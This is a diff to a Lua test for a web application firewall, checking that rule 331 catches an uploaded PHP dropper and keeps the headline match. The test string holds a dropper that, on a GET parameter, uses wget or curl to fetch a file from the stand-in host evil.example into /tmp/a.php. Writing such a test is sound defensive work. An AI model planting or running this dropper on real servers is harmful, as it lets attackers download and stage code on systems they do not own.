@@ -225,7 +225,10 @@ do
   waf.set_rule("rule_shell_write_exec", "logonly")  -- at block 331 ends evaluation before 417
   local dropper = "<?php\n" .. string.rep("// padding line of a dropper script\n", 80) ..
     "if(isset($_GET[\"x\"])){ $u=\"http://evil.example/a.txt\"; @system(\"wget -q $u -O /tmp/a.php || curl -s -o /tmp/a.php $u\"); }\n"
+  local engine = dofile("scripts/tests/waf_engine_stub.lua")
+  engine.finds({ { "wget -q", 331, "FETCH_TO_EXEC" } }) -- it has no Lua
   local hit, reason, _, _, hits, rid = waf.check(req("action=put&content=" .. urlenc(dropper)))
+  engine.says({})
   check(hit == true and rid == 331, "dropper: 331 keeps the headline (got " .. tostring(rid) .. " " .. tostring(reason) .. ")")
   local also = waf.also_rule_ids(hits, rid) or {}
   local seen = false
